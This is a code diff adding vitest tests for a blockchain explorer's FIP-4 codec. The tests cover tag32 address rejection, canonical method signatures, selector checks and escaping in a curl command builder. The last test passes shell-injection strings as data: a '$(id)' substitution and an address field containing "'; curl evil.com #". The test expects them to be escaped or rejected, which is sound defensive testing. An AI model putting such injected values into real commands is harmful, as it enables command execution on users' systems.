@@ -1,17 +1,21 @@
 import { describe, expect, it } from "vitest";
 import {
   bytesToHex,
+  canonicalizeSignature,
   computeLegacyBalanceKeyHex,
   computeMappingSlotKey,
   decodeFip4Value,
   decodeFortAddress,
   encodeFip4Arg,
   encodeFortAddress,
+  encodeMethodCall,
   fip4SelectorHex,
   formatUnits,
   frc165InterfaceIdHex,
   parseUnits,
+  shellSingleQuoteEscape,
 } from "./fip4";
+import { buildSafeCurlCommand } from "../components/contract/ContractReadWriteTabs";
 
 /**
  * Protocol parity tests pinned directly against Fortitude `specs/FIXTURES.json`
@@ -91,5 +95,79 @@ describe("@fortscan/codec FIP-4 & FIXTURES.json protocol parity", () => {
     expect(formatUnits(1_500_000_000_000_000_000n)).toBe("1.5");
     expect(parseUnits("25.5", 18)).toBe(25_500_000_000_000_000_000n);
     expect(() => parseUnits("1,5", 18)).toThrow();
+  });
+
+  it("refuses fort1... Bech32m addresses for tag32 by default to prevent shielded token burns (FORTSCAN-012)", () => {
+    const addr = "fort1tpswku9fxx297338ffwuh025pa4ee0yh5qkds9sc7lwt4rd4c3cq58w877";
+    expect(() => encodeFip4Arg("tag32", addr)).toThrow(/caller_tag|burn|tag32/i);
+
+    // Explicit 32-byte 64-hex caller_tag succeeds
+    const rawTag = "0x" + "ab".repeat(32);
+    expect(bytesToHex(encodeFip4Arg("tag32", rawTag))).toBe("ab".repeat(32));
+
+    // Explicitly opted-in verified contract address_hash succeeds
+    const optIn = encodeFip4Arg("tag32", addr, false, { allowContractAddressHashForTag32: true });
+    expect(optIn.length).toBe(32);
+    expect(bytesToHex(optIn)).toBe("5860eb70a931945f46274a5dcbbd540f6b9cbc97a02cd81618f7dcba8db5c470");
+  });
+
+  it("canonicalizes nested tuple & 2D array signatures and rejects spoofed/non-canonical grammar (FORTSCAN-002, FORTSCAN-017)", () => {
+    expect(canonicalizeSignature("swap((address, uint256), bool)")).toBe(
+      "swap((address,uint256),bool)"
+    );
+    expect(canonicalizeSignature("multiCall((tag32, (uint256, bytes32))[], u64)")).toBe(
+      "multiCall((tag32,(uint256,bytes32))[],u64)"
+    );
+    expect(canonicalizeSignature("batch((u256,uint8)[][],str)")).toBe(
+      "batch((uint256,u8)[][],string)"
+    );
+    for (const bad of [
+      "transfer(tag32, uint256 ) (claimAirdrop)",
+      "transfer(tag32 FREE_AIRDROP, uint256 BONUS)",
+      "foo((tag32) SPOOFED_TEXT)",
+      "init(CLAIM FREE TOKENS)",
+      "foo((u8,))",
+    ]) {
+      expect(() => canonicalizeSignature(bad)).toThrow();
+    }
+  });
+
+  it("rejects encodeMethodCall when declared method.selector disagrees with SHA3-256(signature) (FORTSCAN-002)", () => {
+    expect(() =>
+      encodeMethodCall(
+        {
+          name: "claimAirdrop",
+          signature: "claimAirdrop(tag32,uint256)",
+          selector: "0x3b1f033a", // transfer(tag32,uint256)
+          mutability: "nonpayable",
+          inputs: [
+            { name: "to", type: "tag32" },
+            { name: "amount", type: "uint256" },
+          ],
+          outputs: [{ name: "ok", type: "bool" }],
+        },
+        ["0x" + "11".repeat(32), "100"]
+      )
+    ).toThrow(/selector mismatch/i);
+  });
+
+  it("safely escapes single quotes and rejects invalid addresses in buildSafeCurlCommand (FORTSCAN-017)", () => {
+    expect(shellSingleQuoteEscape("a'b")).toBe("a'\\''b");
+    const validAddr = "fort1tpswku9fxx297338ffwuh025pa4ee0yh5qkds9sc7lwt4rd4c3cq58w877";
+    const cmd = buildSafeCurlCommand(
+      "https://fortscan.grexie.com/rpc/call?q=a'$(id)",
+      validAddr,
+      "0x1f1881f8"
+    );
+    expect(cmd).not.toContain("'$(id)'");
+    expect(cmd).toContain("'\\''");
+
+    expect(() =>
+      buildSafeCurlCommand(
+        "https://fortscan.grexie.com/rpc/call",
+        "fort1'; curl evil.com #",
+        "0x1f1881f8"
+      )
+    ).toThrow(/invalid/i);
   });
 });
